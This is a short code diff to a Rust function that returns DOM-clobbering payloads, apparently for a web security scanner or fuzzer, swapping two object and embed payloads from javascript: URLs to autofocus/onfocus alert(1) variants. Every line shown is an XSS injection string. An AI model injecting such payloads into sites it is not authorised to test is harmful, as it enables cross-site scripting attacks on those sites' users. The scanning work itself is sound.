@@ -11,9 +11,9 @@ pub(crate) fn get_dom_clobbering_payloads() -> Vec<String> {
         // Image with id to clobber src-based lookups
         "<img id={ID} name={ID} src=x onerror=alert(1) class={CLASS}>",
         // Object tag clobbering
-        "<object id={ID} class={CLASS} data=\"javascript:alert(1)\">",
+        "<object id={ID} class={CLASS} onfocus=alert(1) autofocus tabindex=1>",
         // Embed clobbering
-        "<embed id={ID} class={CLASS} src=\"javascript:alert(1)\">",
+        "<embed id={ID} class={CLASS} src=/ onfocus=alert(1) autofocus tabindex=1>",
         // Anchor clobbering targeting settings/options patterns
         "<a id=settings class={CLASS}></a><a id=settings name=debug href=\"javascript:alert(1)\">",
         // Form with output to clobber result properties
